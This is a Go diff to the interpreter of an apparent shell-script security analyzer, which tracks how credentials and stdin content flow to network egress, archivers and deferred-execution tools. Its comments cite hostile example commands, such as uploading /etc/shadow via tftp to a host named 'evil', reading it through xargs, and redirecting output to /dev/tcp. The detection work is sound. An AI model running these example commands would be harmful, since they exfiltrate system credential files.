@@ -2982,16 +3856,11 @@ func (it *interp) assigningBuiltinState(name string, argv []string, cmd *Command
 	switch name {
 	case "mapfile", "readarray":
 		// The array operand (default MAPFILE) receives the lines read from
-		// standard input, so it carries the input's provenance.
-		target := "MAPFILE"
-		if names := readVars(argv); len(names) > 0 && names[0] != "" {
-			target = names[0]
-		}
-		taint := it.stdinTaint
-		if taint.IsBottom() {
-			taint = engine.TaintOf(engine.TaintUntrusted)
-		}
-		it.state.SetUnknown(target, taint)
+		// standard input, so it carries the input's provenance. The operand is
+		// the positional word after every option AND option value: skipping only
+		// the option letter named "1" for `mapfile -n 1 x` and left the real
+		// array untainted (Finding 82).
+		it.state.SetUnknown(mapfileArrayName(argv), it.mapfileTaint())
 
 	case "printf":
 		// `printf -v NAME fmt args…` assigns the formatted text to NAME.
@@ -3015,6 +3884,16 @@ func (it *interp) assigningBuiltinState(name string, argv []string, cmd *Command
 			return
 		}
 	}
+}
+
+// mapfileTaint returns the provenance of the lines mapfile/readarray read from
+// standard input: the input's taint, or untrusted when the input is not fed
+// (the shell's inherited stdin).
+func (it *interp) mapfileTaint() engine.Taint {
+	if it.stdinTaint.IsBottom() {
+		return engine.TaintOf(engine.TaintUntrusted)
+	}
+	return it.stdinTaint
 }
 
 // argvHasSubstText reports whether any argument carries substitution syntax that
@@ -3058,11 +3937,22 @@ func (it *interp) positionalState(name string, argv []string, cmd *Command) {
 			for n := 1; n <= 9; n++ {
 				it.state.Unset(strconv.Itoa(n))
 			}
+			all := engine.TaintBottom()
 			for k, val := range argv[i+1:] {
-				it.state.SetKnown(strconv.Itoa(k+1), val, argTaint(cmd, i+1+k))
+				// Each word's provenance is what the assignment path would
+				// record (the word's taint carries a credential read's label,
+				// Finding 116), and a literal credential path is a secret.
+				t := argTaint(cmd, i+1+k)
+				if engine.SecretPath(val) {
+					t = t.Join(engine.TaintOf(engine.TaintSecret))
+				}
+				it.state.SetKnown(strconv.Itoa(k+1), val, t)
+				all = all.Join(t)
 			}
-			it.state.SetUnknown("@", engine.TaintBottom())
-			it.state.SetUnknown("*", engine.TaintBottom())
+			// "$@" expands to every word after `--`, so it carries all of
+			// their provenance — not bottom (Finding 116).
+			it.state.SetUnknown("@", all)
+			it.state.SetUnknown("*", all)
 			return
 		}
 	case "shift":
@@ -3436,6 +4326,13 @@ func (it *interp) redir(r *syntax.Redirect) {
 		// `&>word` / `&<word`: a file redirection, not a stream dupe, so its
 		// filesystem effect must be reported.
 		if r.Word != nil && !isFdWord(r.Word) {
+			// The operand may name a coprocess's stdin pipe (`>&${CURL[1]}`):
+			// what the statement writes there is what the coprocess body sends,
+			// so the body's egress effects become this statement's sinks
+			// (Finding 95).
+			if r.Op == syntax.DplOut {
+				it.queueCoprocEgress(wordRawText(r.Word))
+			}
 			it.redirectTarget(r, r.Op == syntax.DplIn, true)
 		}
 	case syntax.Hdoc, syntax.DashHdoc:
@@ -3444,8 +4341,12 @@ func (it *interp) redir(r *syntax.Redirect) {
 	case syntax.WordHdoc:
 		// A here-string feeds its expanded word to the command's standard input:
 		// record that provenance, or a credential substituted into it reaches
-		// the sink untainted (Finding 58).
+		// the sink untainted (Finding 58). A credential-shaped environment
+		// variable expanded in the word is reported as an environment read and
+		// its label joined, exactly as an argument word's is (Finding 89).
 		val, known, content := it.expandLiteral(r.Word)
+		content = content.Join(it.envCredentialTaint(r.Word))
+		it.credentialEnvReads(nil, []*syntax.Word{r.Word})
 		if w := wordLiteralText(r.Word); engine.SecretPath(w) {
 			content = content.Join(engine.TaintOf(engine.TaintSecret))
 		}
@@ -3453,6 +4354,11 @@ func (it *interp) redir(r *syntax.Redirect) {
 		// An empty here-string feeds nothing, so it is not a data feed.
 		if !known || val != "" {
 			it.stdinFed = true
+		}
+		if known {
+			// The text is the command's whole input: a stdin-operand consumer
+			// (tftp's command stream, xargs items) reads these words.
+			it.stdin, it.stdinKnown = val, true
 		}
 		it.emit(engine.KindStdio, engine.ScopeBottom(), engine.ModeDirect, engine.CertaintyCertain, engine.TaintBottom(), it.redirectAtom(fromMvdanPos(r.Pos()), r.Op.String()))
 		it.recordRedir(redirOp(r), "", true)
@@ -3552,6 +4458,10 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 				}
 				it.socketFD[r.N.Value] = targetText
 			}
+			// A bare `exec > /dev/tcp/h/p` (fd 1 or 2, or any N) binds the
+			// shell's own descriptor: every later command inherits it, so
+			// the destination outlives the statement (Finding 79).
+			it.recordFDestination(r, kind, len(it.effs)-1, "")
 		}
 		_ = isTCP
 		it.emit(engine.KindIPC, engine.ScopeBottom(), engine.ModeAmbient, engine.CertaintyLikely, taint, it.redirectAtom(fromMvdanPos(w.Pos()), targetText))
@@ -3563,6 +4473,16 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 	kind := engine.KindFSWrite
 	if reading {
 		kind = engine.KindFSRead
+	}
+	// A read through a descriptor alias (/dev/fd/N, /proc/self/fd/N,
+	// /dev/stdin, …) is a read of the file an `exec N<FILE` bound that
+	// descriptor to, so it resolves to the file and its secret label
+	// (Finding 94).
+	resolved := val
+	if reading {
+		if file, ok := it.fdAliasPath(val); ok {
+			resolved, known = file, true
+		}
 	}
 	target := engine.ScopeBottom()
 	switch {
@@ -3587,14 +4507,14 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 			}
 		}
 	case val != "":
-		target = engine.ScopeOf(val)
+		target = engine.ScopeOf(resolved)
 	}
 	if reading {
 		// `cmd < file` feeds the file's content to the command's standard
 		// input: record its provenance so an egress fed only by the
 		// redirection is still seen to carry the data out.
 		content := taint
-		if engine.SecretPath(val) {
+		if engine.SecretPath(resolved) {
 			content = content.Join(engine.TaintOf(engine.TaintSecret))
 		}
 		it.stdinTaint = it.stdinTaint.Join(content)
@@ -3606,6 +4526,11 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 		default:
 			it.stdinFed = val != "" && val != "/dev/null"
 		}
+		// A bare `exec N<FILE` binds the descriptor for the rest of the
+		// program: remember the file so /dev/fd/N resolves to it (Finding 94).
+		if it.persistFD && known && resolved != "" {
+			it.fdBoundFile(redirFD(r, reading), resolved)
+		}
 	}
 	if isProcSubstWord(w) && reading {
 		// The body's own FSRead already reports the read; emitting a second,
@@ -3613,6 +4538,21 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 		return
 	}
 	it.emit(kind, target, engine.ModeDirect, engine.CertaintyCertain, taint, it.redirectAtom(fromMvdanPos(w.Pos()), val))
+	if !reading {
+		it.recordFDestination(r, kind, len(it.effs)-1, resolved)
+	}
+}
+
+// redirFD returns the descriptor a redirection applies to: the explicit
+// prefix (3<), else 0 for an input and 1 for an output redirection.
+func redirFD(r *syntax.Redirect, reading bool) string {
+	if r.N != nil && r.N.Value != "" {
+		return r.N.Value
+	}
+	if reading {
+		return "0"
+	}
+	return "1"
 }
 
 // devNet parses a /dev/tcp or /dev/udp pseudo-path into its host and port.
@@ -3632,7 +4572,17 @@ func devNet(s string) (host, port string, isTCP, ok bool) {
 }
 
 func (it *interp) heredoc(w *syntax.Word) {
-	it.expandLiteral(w)
+	val, known, content := it.expandLiteral(w)
+	// A here-document is stdin's whole text: a credential-shaped environment
+	// variable expanded in the body is an environment read whose label the
+	// input carries (Finding 89), and the text itself is what a stdin-operand
+	// consumer (tftp, xargs) reads.
+	content = content.Join(it.envCredentialTaint(w))
+	it.credentialEnvReads(nil, []*syntax.Word{w})
+	it.stdinTaint = it.stdinTaint.Join(content)
+	if known {
+		it.stdin, it.stdinKnown = val, true
+	}
 	pos := Pos{}
 	if w != nil {
 		pos = fromMvdanPos(w.Pos())
@@ -3838,6 +4788,30 @@ var stdinCodeClients = map[string]bool{
 	"gdb": true, "lldb": true, "ssh": true, "redis-cli": true,
 	"ftp": true, "sftp": true, "mongo": true, "mongosh": true,
 	"sqlcmd": true, "sqlplus": true, "pscale": true,
+	// Deferred shell execution: at/batch read the job's commands from standard
+	// input (man at: "read commands from standard input … using /bin/sh"), and
+	// `crontab -` installs the crontab lines cron later runs through
+	// SHELL=/bin/sh. A script delivered on stdin must reach the same ⊤ verdict
+	// as `… | bash` (Finding 8).
+	"at": true, "batch": true, "crontab": true,
+	// JVM and scripting interpreters whose bare form reads a program from
+	// standard input (scala/groovy/jshell/kotlin/clojure/kscript REPLs). Their
+	// SCRIPT positionals are declared CodeExec, but with no operand the row
+	// binds nothing and the stdin program vanished (Finding 21).
+	"scala": true, "groovy": true, "groovysh": true, "jshell": true,
+	"kotlin": true, "clojure": true, "kscript": true,
+}
+
+// deferredExecutionClient reports whether name schedules the commands it reads
+// for later execution (at/batch/crontab). Their knowledge-base rows declare the
+// Persist effect of scheduling, which must survive beside the ⊤ the stdin
+// script adds (Findings 8/53).
+func deferredExecutionClient(name string) bool {
+	switch name {
+	case "at", "batch", "crontab":
+		return true
+	}
+	return false
 }
 
 // stdinCodeClient reports whether the invocation could execute a command language
@@ -3885,6 +4859,16 @@ func isProcSubstWord(w *syntax.Word) bool {
 // side: it can add a report entry, never remove one (Findings 8/67/70).
 func (it *interp) credentialOperandReads(args []argWord) {
 	for _, a := range args {
+		// A descriptor alias (/dev/fd/N, /proc/self/fd/N, /dev/stdin) names
+		// the file an `exec N<FILE` bound the descriptor to: the read is of
+		// that file, with its secret label (Finding 94).
+		if file, ok := it.fdAliasPath(a.val); ok {
+			if engine.SecretPath(file) || it.stagedPath(file) {
+				it.emit(engine.KindFSRead, engine.ScopeOf(file), engine.ModeDirect, engine.CertaintyCertain,
+					a.taint.Join(engine.TaintOf(engine.TaintSecret)), it.redirectAtom(a.pos, a.val))
+				continue
+			}
+		}
 		// A literal operand's read is already reported by the binder for the
 		// commands that declare a read parameter; what is missing for it is only
 		// the resolution of a path relative to the shell's current directory
@@ -3899,6 +4883,433 @@ func (it *interp) credentialOperandReads(args []argWord) {
 			engine.CertaintyCertain,
 			a.taint.Join(engine.TaintOf(engine.TaintSecret)),
 			it.redirectAtom(a.pos, p))
+	}
+}
+
+// stdinOperandWords returns the items a command received on standard input when
+// that input is statically known — the folded output of echo/printf, a
+// here-string — split on whitespace and quotes: `echo /etc/shadow | xargs cat`,
+// `echo /etc/shadow | cpio -o`, `tftp evil <<< $'put /etc/shadow'`. The second
+// result is false when the input is unknown or the command is not fed.
+func (it *interp) stdinOperandWords() ([]string, bool) {
+	if !it.stdinFed || !it.stdinKnown || strings.TrimSpace(it.stdin) == "" {
+		return nil, false
+	}
+	return strings.FieldsFunc(it.stdin, func(r rune) bool {
+		switch r {
+		case ' ', '\t', '\n', '\r', '\x00', '\'', '"':
+			return true
+		}
+		return false
+	}), true
+}
+
+// secretStdinRead emits the FSRead a command performs on a path it took from
+// standard input (Finding 84's xargs, Finding 125's cpio -o/pax -w): the items
+// arrive as the command's operands, so each one that names credential material
+// is a secret read, and the archive/payload the command then produces carries
+// the label.
+func (it *interp) secretStdinRead(pos Pos, words []string) {
+	for _, w := range words {
+		if !engine.SecretPath(w) {
+			continue
+		}
+		it.emit(engine.KindFSRead, engine.ScopeOf(w), engine.ModeDirect,
+			engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(pos, w))
+	}
+}
+
+// stdinCommandWords are the commands whose operand list is fed by standard
+// input rather than by argv: `xargs CMD` appends the items to CMD's operands,
+// `cpio -o`/`pax -w` archive the files the items name.
+var stdinOperandCommands = map[string]bool{"cpio": true, "pax": true}
+
+// splitAttachedXargsPlaceholders splits every option word that carries the
+// xargs replacement string into the option token and a separate operand word
+// (Finding 145): `curl -d@{}` becomes `-d` and `@{}`, `--data=@{}` becomes
+// `--data` and `@{}`, `rm -f{}` becomes `-f` and `{}`. The option then binds
+// the operand in the binder exactly as the spaced spelling does, and the
+// placeholder loop widens the operand to the unknown input file.
+func splitAttachedXargsPlaceholders(argvW []argWord, repl string) []argWord {
+	out := make([]argWord, 0, len(argvW)+1)
+	for _, a := range argvW {
+		if !a.lit || !strings.HasPrefix(a.val, "-") || !strings.Contains(a.val, repl) {
+			out = append(out, a)
+			continue
+		}
+		k := strings.Index(a.val, repl)
+		opt := a.val[:k]
+		var glue strings.Builder
+		for len(opt) > 2 && (strings.HasSuffix(opt, "@") || strings.HasSuffix(opt, "=")) {
+			glue.WriteString(opt[len(opt)-1:])
+			opt = opt[:len(opt)-1]
+		}
+		if len(opt) < 2 {
+			out = append(out, a)
+			continue
+		}
+		optWord := a
+		optWord.val = opt
+		out = append(out, optWord)
+		opWord := a
+		opWord.val, opWord.lit = strings.ReplaceAll(glue.String(), "=", "")+a.val[k:], true
+		out = append(out, opWord)
+	}
+	return out
+}
+
+// hasXargsWrapper reports whether the invocation is an xargs payload.
+func hasXargsWrapper(wrappers []*Wrapper) bool {
+	for _, w := range wrappers {
+		if w != nil && w.Name == WrapXargs {
+			return true
+		}
+	}
+	return false
+}
+
+// findStdout returns the paths a find(1) invocation prints when every match is
+// statically one file: a single literal root and a single literal -name/-iname
+// pattern (Finding 84). args are find's operands (the command name excluded).
+// The separator is NUL for -print0 and a newline otherwise.
+func findStdout(args []*Word) (string, bool) {
+	if len(args) == 0 {
+		return "", false
+	}
+	root, pattern := "", ""
+	nul := false
+	for _, w := range args {
+		if w == nil || !w.Literal {
+			break
+		}
+		if strings.HasPrefix(w.Value, "-") || w.Value == "!" || w.Value == "(" || w.Value == ")" {
+			break
+		}
+		root = w.Value
+	}
+	for i := 0; i < len(args); i++ {
+		w := args[i]
+		if w == nil || !w.Literal {
+			continue
+		}
+		switch {
+		case (w.Value == "-name" || w.Value == "-iname") && i+1 < len(args) && args[i+1] != nil && args[i+1].Literal:
+			pattern = args[i+1].Value
+		case w.Value == "-print0":
+			nul = true
+		}
+	}
+	if root == "" || pattern == "" {
+		return "", false
+	}
+	sep := "\n"
+	if nul {
+		sep = "\x00"
+	}
+	return strings.TrimRight(root, "/") + "/" + pattern + sep, true
+}
+
+// recursiveReaders maps a command to the test that decides whether its
+// operands are read recursively (Finding 152): a recursive reader of a
+// directory that contains credential material archives that material.
+var recursiveReaders = map[string]func(argv []string) bool{
+	"cp":    func(argv []string) bool { return hasShortFlag(argv, "rRa") || hasLongFlag(argv, "--recursive") },
+	"scp":   func(argv []string) bool { return hasShortFlag(argv, "r") },
+	"rsync": func(argv []string) bool { return hasShortFlag(argv, "ar") },
+	"zip":   func(argv []string) bool { return hasShortFlag(argv, "r") },
+	"7z":    func(argv []string) bool { return len(argv) > 0 && argv[0] == "a" },
+	"7za":   func(argv []string) bool { return len(argv) > 0 && argv[0] == "a" },
+	"tar":   func(argv []string) bool { return tarCreates(argv) },
+	"pax":   func(argv []string) bool { return hasShortFlag(argv, "w") },
+	"cpio":  func(argv []string) bool { return hasShortFlag(argv, "o") },
+}
+
+// tarCreates reports whether a tar invocation creates an archive: the c flag
+// in a short cluster (`-czf`, `-xc` is not), or the traditional spelling where
+// the first word is the bare cluster itself (`tar czf - /etc`).
+func tarCreates(argv []string) bool {
+	if len(argv) > 0 && !strings.HasPrefix(argv[0], "-") {
+		return strings.ContainsAny(argv[0], "c")
+	}
+	return hasShortFlag(argv, "c")
+}
+
+// hasShortFlag reports whether some single-dash cluster of argv carries the
+// letter c as a flag (`tar czf`, `cp -r`, `zip -r`). A cluster that carries a
+// ':' or '=' is an attached-value spelling and is not a flag bundle.
+func hasShortFlag(argv []string, letters string) bool {
+	for _, a := range argv {
+		if len(a) < 2 || a[0] != '-' || a[1] == '-' {
+			continue
+		}
+		if strings.ContainsAny(a, ":=") {
+			continue
+		}
+		if strings.ContainsAny(a[1:], letters) {
+			return true
+		}
+	}
+	return false
+}
+
+// hasLongFlag reports whether argv carries the long option name.
+func hasLongFlag(argv []string, name string) bool {
+	for _, a := range argv {
+		if a == name || strings.HasPrefix(a, name+"=") {
+			return true
+		}
+	}
+	return false
+}
+
+// optionValueOptions are the short options whose following word is a value
+// (not an operand) for the archive tools whose -C/-D joins below need to know
+// which words are operands.
+var tarValueOptions = map[string]bool{"-f": true, "-C": true, "-b": true, "-V": true, "-F": true, "-L": true, "-T": true}
+
+// commandSpecificSecretReads reports the secret reads of command shapes the
+// binder cannot see: operands taken from standard input (xargs, cpio -o, pax
+// -w, tftp), operands relative to a -C directory (tar/pax/cpio), recursive
+// reads of a directory that contains credential material, the jq `env` dump and
+// split/csplit's generated-name family. Each is an over-approximation that only
+// ever adds a read effect.
+func (it *interp) commandSpecificSecretReads(name string, argvW []argWord, wrappers []*Wrapper, stmt Pos) {
+	argv := make([]string, 0, len(argvW))
+	for _, a := range argvW {
+		argv = append(argv, a.val)
+	}
+	pos := stmt
+	if len(argvW) > 0 && !argvW[0].pos.IsZero() {
+		pos = argvW[0].pos
+	}
+	words, fed := it.stdinOperandWords()
+	switch {
+	case name == "jq":
+		// jq's `env`/`$ENV` output the whole environment (Finding 138).
+		for _, a := range argv {
+			if jqReadsEnvironment(a) {
+				it.emit(engine.KindEnvRead, engine.ScopeBottom(), engine.ModeDirect,
+					engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(pos, a))
+			}
+		}
+	case name == "tftp":
+		// tftp reads its command stream from stdin: `put FILE` uploads FILE.
+		if fed {
+			for i, w := range words {
+				if (w != "put" && w != "get") || i+1 >= len(words) {
+					continue
+				}
+				target := words[i+1]
+				if w == "put" && engine.SecretPath(target) {
+					it.emit(engine.KindFSRead, engine.ScopeOf(target), engine.ModeDirect,
+						engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(pos, target))
+				}
+			}
+		}
+	case hasXargsWrapper(wrappers) || stdinOperandCommands[name]:
+		// xargs appends the items to its command's operands; cpio -o and pax -w
+		// archive the files the items name (Findings 84/125).
+		if fed {
+			it.secretStdinRead(pos, words)
+		}
+	}
+	// tar/pax/cpio -C DIR (cpio: -D DIR): the operands are relative to DIR.
+	switch name {
+	case "tar", "pax", "cpio":
+		dirOpt := "-C"
+		if name == "cpio" {
+			dirOpt = "-D"
+		}
+		dir := ""
+		for i := 0; i < len(argv); i++ {
+			a := argv[i]
+			switch {
+			case a == dirOpt && i+1 < len(argv):
+				dir = argv[i+1]
+				i++
+			case strings.HasPrefix(a, "--directory="):
+				dir = strings.TrimPrefix(a, "--directory=")
+			}
+		}
+		if dir != "" {
+			for i, a := range argv {
+				if a == "" || strings.HasPrefix(a, "-") || isTarValueOperand(argv, i) {
+					continue
+				}
+				if a == dir {
+					continue
+				}
+				joined := a
+				if !strings.HasPrefix(a, "/") {
+					joined = strings.TrimRight(dir, "/") + "/" + a
+				}
+				if engine.SecretPath(joined) {
+					it.emit(engine.KindFSRead, engine.ScopeOf(joined), engine.ModeDirect,
+						engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(argvW[i].pos, joined))
+				}
+			}
+		}
+	}
+	// A recursive reader of a directory holding credential material (Finding
+	// 152).
+	if recursive, ok := recursiveReaders[name]; ok && recursive(argv) {
+		for i, a := range argv {
+			if a == "" || strings.HasPrefix(a, "-") || isTarValueOperand(argv, i) {
+				continue
+			}
+			// An archiver whose KB row binds its operands as writes (7z a)
+			// reports no read of them; the read is the exfiltration source
+			// (Findings 125/126).
+			if engine.SecretPath(a) {
+				it.emit(engine.KindFSRead, engine.ScopeOf(a), engine.ModeDirect,
+					engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(argvW[i].pos, a))
+				continue
+			}
+			if engine.SecretAncestorPath(a) {
+				it.emit(engine.KindFSRead, engine.ScopeOf(a), engine.ModeDirect,
+					engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(argvW[i].pos, a))
+			}
+		}
+	}
+}
+
+// isTarValueOperand reports whether argv[i] is the VALUE of the preceding
+// archive-tool option (the archive name after -f or a cluster carrying f, the
+// directory after -C) and therefore not a file operand.
+func isTarValueOperand(argv []string, i int) bool {
+	if i == 0 {
+		return false
+	}
+	p := argv[i-1]
+	if tarValueOptions[p] {
+		return true
+	}
+	return len(p) > 2 && p[0] == '-' && p[1] != '-' && !strings.ContainsAny(p, ":=") && strings.ContainsAny(p[1:], "fC")
+}
+
+// jqReadsEnvironment reports whether a jq filter text reads the environment:
+// the `env` builtin or the `$ENV` variable, as a word of their own (Finding
+// 138: `env`, `env.AWS_SECRET_ACCESS_KEY`, `$ENV.FOO`).
+func jqReadsEnvironment(filter string) bool {
+	isWord := func(c byte) bool {
+		return c == '_' || (c >= '0' && c <= '9') || (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z')
+	}
+	for _, tok := range []string{"env", "$ENV"} {
+		for start := 0; ; {
+			j := strings.Index(filter[start:], tok)
+			if j < 0 {
+				break
+			}
+			at := start + j
+			end := at + len(tok)
+			if (at == 0 || !isWord(filter[at-1])) && (end >= len(filter) || !isWord(filter[end])) {
+				return true
+			}
+			start = at + 1
+		}
+	}
+	return false
+}
+
+// stageGeneratedPrefixes records the generated-name family split/csplit wrote
+// when the statement handled credential material (Finding 85): the model can
+// only name PREFIX, so a later read of PREFIXaa or PREFIX* must still match.
+func (it *interp) stageGeneratedPrefixes(name string, nameOK bool, argv []string, effStart int) {
+	if !nameOK || it.staged == nil {
+		return
+	}
+	var prefix string
+	switch name {
+	case "split":
+		ops := splitOperands(argv)
+		if len(ops) >= 2 {
+			prefix = ops[len(ops)-1]
+		} else {
+			prefix = "x"
+		}
+	case "csplit":
+		prefix = "xx"
+		for i := 0; i < len(argv); i++ {
+			switch {
+			case argv[i] == "-f" && i+1 < len(argv):
+				prefix = argv[i+1]
+			case strings.HasPrefix(argv[i], "--prefix="):
+				prefix = strings.TrimPrefix(argv[i], "--prefix=")
+			case strings.HasPrefix(argv[i], "-f") && len(argv[i]) > 2:
+				prefix = argv[i][2:]
+			}
+		}
+	default:
+		return
+	}
+	for i := effStart; i < len(it.effs); i++ {
+		if engine.IsSecretRead(it.effs[i]) {
+			engine.StageGeneratedPrefix(it.staged, prefix)
+			return
+		}
+	}
+}
+
+// splitValueOptions are split's value-taking options.
+var splitValueOptions = map[string]bool{
+	"-b": true, "-C": true, "-l": true, "-a": true, "-n": true, "-t": true,
+	"--bytes": true, "--line-bytes": true, "--lines": true, "--suffix-length": true,
+	"--number": true, "--separator": true, "--additional-suffix": true,
+}
+
+// splitOperands returns split's non-option operands (INPUT, PREFIX).
+func splitOperands(argv []string) []string {
+	var ops []string
+	opts := true
+	for i := 0; i < len(argv); i++ {
+		a := argv[i]
+		if !opts {
+			ops = append(ops, a)
+			continue
+		}
+		switch {
+		case a == "--":
+			opts = false
+		case splitValueOptions[a]:
+			i++
+		case strings.HasPrefix(a, "--") && strings.Contains(a, "="):
+		case strings.HasPrefix(a, "-"):
+		default:
+			ops = append(ops, a)
+		}
+	}
+	return ops
+}
+
+// credentialEnvPathReads reports a read of a credential FILE named by a
+// path-bearing environment variable (Finding 115): `cat $KUBECONFIG` reads the
+// kubeconfig, so the operand's unknown target is a secret read even though the
+// variable's name is not credential-shaped. Printing the variable alone moves
+// only the path and is left untouched.
+func (it *interp) credentialEnvPathReads(words []*syntax.Word) {
+	seen := make(map[string]bool, 2)
+	for _, w := range words {
+		if w == nil {
+			continue
+		}
+		pos := fromMvdanPos(w.Pos())
+		var walk func(parts []syntax.WordPart)
+		walk = func(parts []syntax.WordPart) {
+			for _, p := range parts {
+				switch p := p.(type) {
+				case *syntax.DblQuoted:
+					walk(p.Parts)
+				case *syntax.ParamExp:
+					if p == nil || p.Param == nil || p.Excl || seen[p.Param.Value] || !engine.SecretPathEnvName(p.Param.Value) {
+						continue
+					}
+					seen[p.Param.Value] = true
+					it.emit(engine.KindFSRead, engine.ScopeTop(), engine.ModeDirect,
+						engine.CertaintyCertain, engine.TaintOf(engine.TaintSecret), it.redirectAtom(pos, p.Param.Value))
+				}
+			}
+		}
+		walk(w.Parts)
 	}
 }
 
@@ -4019,9 +5430,19 @@ func (it *interp) walkEnvReadParts(w *syntax.Word, emit func(string, Pos)) {
 		for _, p := range parts {
 			switch p := p.(type) {
 			case *syntax.ParamExp:
-				if p.Param != nil {
-					emit(p.Param.Value, pos)
+				if p.Param == nil {
+					continue
 				}
+				if p.Excl && p.Names == 0 {
+					// `${!F}` reads the variable NAMED by F: when F's value is
+					// statically a credential-shaped environment name, the read
+					// is an environment read of that variable (Finding 83).
+					if v := it.state.Get(p.Param.Value); v != nil && v.Set && v.Known && v.Value != "" {
+						emit(v.Value, pos)
+					}
+					continue
+				}
+				emit(p.Param.Value, pos)
 			case *syntax.DblQuoted:
 				walk(p.Parts)
 			}
@@ -4043,8 +5464,25 @@ func (it *interp) credentialPathOf(text string, relativeOnly bool) (string, bool
 		if !relativeOnly && engine.SecretPath(frag) {
 			return frag, true
 		}
+		// A dynamic spelling of a staged path (`cat /tmp/x*` after `split FILE
+		// /tmp/x`, Finding 85) reads staged credential material.
+		if !relativeOnly && it.staged != nil && engine.StagedMatch(engine.PathKey(frag), it.staged) {
+			return frag, true
+		}
 		if it.state.PWD != "" && !strings.HasPrefix(frag, "/") {
 			if j := path.Join(it.state.PWD, frag); engine.SecretPath(j) {
+				return j, true
+			}
+		}
+		// The working directory may also be one of the CDPATH candidates a
+		// `cd NAME` left behind (Finding 80): the read is resolved against
+		// every one of them, so a credential the shell may have entered is
+		// still reported rather than narrowed to the fallback directory.
+		for _, base := range it.state.CwdAlt {
+			if base == "" || strings.HasPrefix(frag, "/") {
+				continue
+			}
+			if j := path.Join(base, frag); engine.SecretPath(j) {
 				return j, true
 			}
 		}
@@ -4109,6 +5547,32 @@ func wrapperText(ws []*Wrapper) string {
 		}
 	}
 	return strings.Join(names, " ")
+}
+
+// bareEnvDump reports whether a wrapper-only invocation is a bare `env` — with
+// no command word after its options and NAME=value operands. That form prints
+// the process environment, exactly like `printenv`, so it is a whole-
+// environment read (secret-bearing) and not an unbounded execution. Peeling
+// `env` leaves no effective command, and the generic wrapper-only branch would
+// otherwise report CodeExec[⊤] for the benign `env | sort` spelling.
+//
+// `-S`/`--split-string` is excluded: its value is a command string env runs
+// (`env -S 'id'`), not an environment dump, and remains on the ⊤ path.
+func bareEnvDump(ws []*Wrapper) bool {
+	if len(ws) == 0 {
+		return false
+	}
+	for _, w := range ws {
+		if w == nil || w.Name != WrapEnv {
+			return false
+		}
+		for _, opt := range w.Options {
+			if opt == "-S" || opt == "--split-string" {
+				return false
+			}
+		}
+	}
+	return true
 }
 
 // xargsPlaceholderPathish reports whether the replacement placeholder occupies
